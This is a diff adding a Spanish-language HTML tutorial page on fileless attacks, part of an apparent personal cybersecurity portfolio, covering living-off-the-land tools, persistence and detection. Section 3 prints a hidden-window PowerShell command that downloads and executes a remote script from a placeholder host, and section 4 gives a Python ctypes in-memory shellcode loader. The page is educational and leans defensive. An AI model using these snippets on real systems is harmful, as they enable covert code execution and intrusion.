@@ -1,0 +1,100 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <title>Ataques Fileless (Sin Archivos) en Ciberseguridad</title>
+  <style>
+    body { font-family: 'Segoe UI', sans-serif; margin: 40px; background-color: #fff; color: #111; line-height: 1.75; }
+    h1, h2, h3 { color: #263238; }
+    code { background: #eceff1; padding: 2px 6px; border-radius: 4px; font-family: monospace; }
+    pre { background: #eceff1; padding: 12px; border-left: 4px solid #263238; overflow-x: auto; border-radius: 5px; }
+    .highlight { background-color: #f1f8e9; border-left: 5px solid #8bc34a; padding: 15px; border-radius: 5px; margin-top: 20px; }
+    section { margin-bottom: 50px; }
+  </style>
+</head>
+<body>
+  <h1>Ataques Fileless en Ciberseguridad</h1>
+  <p>Los ataques <strong>fileless</strong> son técnicas avanzadas utilizadas por atacantes para ejecutar código malicioso directamente en la memoria del sistema sin escribir archivos en disco. Esto los hace difíciles de detectar con antivirus tradicionales.</p>
+
+  <section>
+    <h2>1. ¿Qué es un ataque fileless?</h2>
+    <ul>
+      <li>No deja rastro en disco</li>
+      <li>Se ejecuta en memoria (RAM)</li>
+      <li>Usa procesos legítimos del sistema (Living off the Land)</li>
+    </ul>
+    <div class="highlight">🎯 Se ejecutan comúnmente usando PowerShell, WMI, scripts en memoria o macros en documentos ofimáticos.</div>
+  </section>
+
+  <section>
+    <h2>2. Técnicas comunes de ataques sin archivos</h2>
+    <ul>
+      <li>PowerShell para cargar payloads desde memoria</li>
+      <li>Uso de <code>regsvr32</code>, <code>mshta</code> o <code>rundll32</code></li>
+      <li>Inyección de código en procesos (process hollowing)</li>
+      <li>Uso de scheduled tasks o WMI events</li>
+    </ul>
+  </section>
+
+  <section>
+    <h2>3. Ejemplo de ejecución en memoria (PowerShell)</h2>
+    <pre><code>powershell -nop -w hidden -c "IEX(New-Object Net.WebClient).DownloadString('http://host/payload.ps1')"</code></pre>
+    <p>Este comando descarga y ejecuta un script malicioso sin almacenarlo físicamente.</p>
+  </section>
+
+  <section>
+    <h2>4. Python y ataques fileless</h2>
+    <p>Python puede actuar como orquestador para ejecutar payloads directamente en memoria:</p>
+    <pre><code>import ctypes, base64
+
+# Simulación de shellcode codificado
+shellcode = base64.b64decode("fQ==")
+
+# Reservar espacio y ejecutar desde memoria
+ptr = ctypes.windll.kernel32.VirtualAlloc(None, len(shellcode), 0x3000, 0x40)
+ctypes.windll.kernel32.RtlMoveMemory(ptr, shellcode, len(shellcode))
+ht = ctypes.windll.kernel32.CreateThread(None, 0, ptr, None, 0, None)
+ctypes.windll.kernel32.WaitForSingleObject(ht, -1)</code></pre>
+    <div class="highlight">🚫 Muy difícil de detectar, ya que el código solo vive en RAM</div>
+  </section>
+
+  <section>
+    <h2>5. Persistencia sin archivos</h2>
+    <ul>
+      <li>Entradas en el registro (<code>Run</code> o <code>WMI Event Consumers</code>)</li>
+      <li>Uso de <code>schtasks</code> para tareas programadas sin binarios</li>
+      <li>Ofuscación de payloads con codificación en base64 u otros</li>
+    </ul>
+  </section>
+
+  <section>
+    <h2>6. Prevención y detección</h2>
+    <ul>
+      <li>Monitoreo de procesos que lanzan PowerShell o cmd.exe</li>
+      <li>Detección de comportamientos anómalos (EDR/UEBA)</li>
+      <li>Restricciones en macros y ejecución remota</li>
+      <li>Integración con Sysmon y correlación en SIEM</li>
+    </ul>
+    <div class="highlight">🔐 Los antivirus tradicionales no detectan bien estos ataques: se requiere visibilidad en procesos, memoria y eventos del sistema.</div>
+  </section>
+
+  <section>
+    <h2>7. Aplicaciones en Ciberseguridad</h2>
+    <ul>
+      <li>✅ Blue Team: desarrollo de reglas para Sysmon y YARA</li>
+      <li>🧪 Red Team: testing de EDRs y evaluación de postura defensiva</li>
+      <li>🧠 Detección basada en Machine Learning (clasificación de eventos en tiempo real)</li>
+    </ul>
+  </section>
+
+  <section>
+    <h2>8. Conclusión</h2>
+    <p>Los ataques fileless representan una de las amenazas más sofisticadas y efectivas. Python puede jugar un papel crucial tanto en su simulación como en su detección. Dominar estas técnicas es esencial para cualquier profesional de ciberseguridad moderno.</p>
+  </section>
+   <p><strong>
+© 2026 [sualba.dev] Todos los derechos reservados
+
+Este material forma parte de mi portfolio profesional y ha sido desarrollado como parte de mi formación en ciberseguridad. 
+</strong></p>
+</body>
+</html>
